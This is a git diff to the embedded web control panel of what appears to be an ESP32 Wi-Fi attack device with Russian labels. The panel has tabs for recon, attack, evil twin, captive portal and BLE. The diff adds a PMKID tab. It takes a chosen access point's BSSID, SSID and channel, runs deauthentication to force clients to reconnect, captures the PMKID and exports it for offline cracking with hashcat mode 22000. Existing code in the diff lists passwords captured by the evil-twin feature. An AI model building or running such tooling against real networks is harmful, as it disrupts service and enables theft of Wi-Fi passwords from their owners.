@@ -67,8 +67,10 @@ const char INDEX_HTML[] PROGMEM = R"HTMLPAGE(
   <button data-t="recon" class="on">РАЗВЕДКА</button>
   <button data-t="attack">АТАКА</button>
   <button data-t="twin">ДВОЙНИК</button>
+  <button data-t="pmkid">PMKID</button>
   <button data-t="portal">ПОРТАЛ</button>
   <button data-t="ble">BLE</button>
+  <button data-t="wids">ЗАЩИТА</button>
   <button data-t="logs">ЛОГИ</button>
 </nav>
 
@@ -169,6 +171,31 @@ pwned_01</textarea>
     </div>
   </div>
 
+  <!-- PMKID -->
+  <div class="tab" id="t-pmkid">
+    <div class="card">
+      <h3>PMKID — захват без клиента</h3>
+      <div class="warn" style="margin:0 0 8px">Многие точки выдают <b>PMKID</b> в первом кадре EAPOL при
+        подключении, поэтому хватает <b>одного кадра от точки</b> — клиент и полное рукопожатие не нужны.
+        Деаут ненадолго заставляет клиентов переподключиться, чтобы точка снова прислала M1; как только PMKID
+        пойман, деаут останавливается сам. Хэш взламывается офлайн: <b>hashcat -m 22000</b>. Не все точки
+        отдают PMKID. Только авторизованные тесты.</div>
+      <label>Цель (из последнего скана)</label>
+      <select id="pmPick"><option value="">— выберите точку —</option></select>
+      <label>Имя сети (SSID)</label><input id="pmSsid" placeholder="Имя целевой сети">
+      <div class="row">
+        <div><label>BSSID</label><input id="pmB" placeholder="AA:BB:CC:DD:EE:FF"></div>
+        <div><label>Канал</label><input id="pmC" type="number" value="1"></div>
+      </div>
+      <div class="row"><button class="act" id="pmStart">ЗАХВАТИТЬ PMKID</button>
+      <button class="act stop" id="pmStop">СТОП</button>
+      <button class="act sec" id="pmHc">HC22000</button></div>
+      <div class="status" id="pmSt"></div>
+      <div class="grid" id="pmStats" style="margin-top:8px"></div>
+      <div class="status mac" id="pmHash" style="margin-top:6px;word-break:break-all"></div>
+    </div>
+  </div>
+
   <!-- PORTAL -->
   <div class="tab" id="t-portal">
     <div class="card">
@@ -264,7 +291,7 @@ function renderScan(){const n=[...lastScan].sort((a,b)=>b.rssi-a.rssi);
     <td>${x.ch}</td><td>${x.enc}</td><td class="${sig(x.rssi)}">${x.rssi}</td></tr>`).join('');
   const opts='<option value="">— выберите точку —</option>'+
     n.map((x,i)=>`<option value="${i}">${(x.ssid||x.bssid)} (кан${x.ch})</option>`).join('');
-  $('#dPick').innerHTML=opts; $('#twPick').innerHTML=opts;
+  $('#dPick').innerHTML=opts; $('#twPick').innerHTML=opts; $('#pmPick').innerHTML=opts;
   window._pn=n;}
 $('#scan').onclick=scan;
 $('#auto').onclick=e=>{if(autoT){clearInterval(autoT);autoT=null;e.target.textContent='АВТО: ВЫКЛ';}
@@ -317,6 +344,21 @@ async function twEvidence(){try{const d=await j('/api/eviltwin/evidence');
   $('#twRows').innerHTML=(d.rows||[]).slice().reverse().map(x=>
     `<tr><td>${(x.t/1000|0)}с</td><td class="mac">${x.mac}</td><td class="mac">${(x.pass||'').replace(/</g,'&lt;')||'—'}</td><td>${pr(x.result)}</td></tr>`).join('');}catch(e){}}
 
+// ---- pmkid ----
+$('#pmPick').onchange=e=>{const x=window._pn&&window._pn[e.target.value];
+  if(x){$('#pmB').value=x.bssid;$('#pmC').value=x.ch;$('#pmSsid').value=x.ssid;}};
+$('#pmStart').onclick=async()=>{const r=await j('/api/pmkid/start?'+qs({bssid:$('#pmB').value,ssid:$('#pmSsid').value,ch:$('#pmC').value}));
+  $('#pmSt').innerHTML=r.ok?'<span class="on-txt">● захват + деаут… ждём M1 от точки</span>':'ошибка: неверный BSSID / SSID / канал';};
+$('#pmStop').onclick=async()=>{await j('/api/pmkid/stop');$('#pmSt').textContent='остановлено';};
+$('#pmHc').onclick=()=>{location.href='/api/pmkid/export.hc22000';};
+async function pmPoll(){if(!$('#t-pmkid').classList.contains('on'))return;
+  try{const d=await j('/api/pmkid/status');
+  $('#pmStats').innerHTML=[['Статус',d.running?(d.captured?'✓ пойман':'захват…'):'стоп'],['Канал',d.ch],
+    ['M1 кадров',d.m1seen],['PMKID',d.captured?'✓':'—']]
+    .map(([k,v])=>`<div class="stat"><div class="k">${k}</div><div class="v">${v}</div></div>`).join('');
+  $('#pmHash').innerHTML=d.captured?('<b>PMKID:</b> '+d.pmkid+'<br><b>AP:</b> '+d.ap+' <b>STA:</b> '+d.sta+
+    '<br>hashcat -m 22000 (нажмите HC22000 для экспорта)'):'';}catch(e){}}
+
 // ---- portal ----
 $('#pStart').onclick=async()=>{const r=await j('/api/portal/start?'+qs({ssid:$('#pSsid').value,tmpl:$('#pTmpl').value}));
   $('#pSt').innerHTML=r.ok?'<span class="on-txt">● портал запущен — переподключитесь к открытой сети, управление на /panel</span>':'ошибка';};
@@ -346,7 +388,7 @@ $('#lgClr').onclick=async()=>{if(confirm('Очистить перехвачен�
 
 // pollers
 info();setInterval(info,4000);
-setInterval(()=>{atkStatus();sfStatus();bleStatus();twPoll();},2000);
+setInterval(()=>{atkStatus();sfStatus();bleStatus();twPoll();pmPoll();},2000);
 </script>
 </body>
 </html>
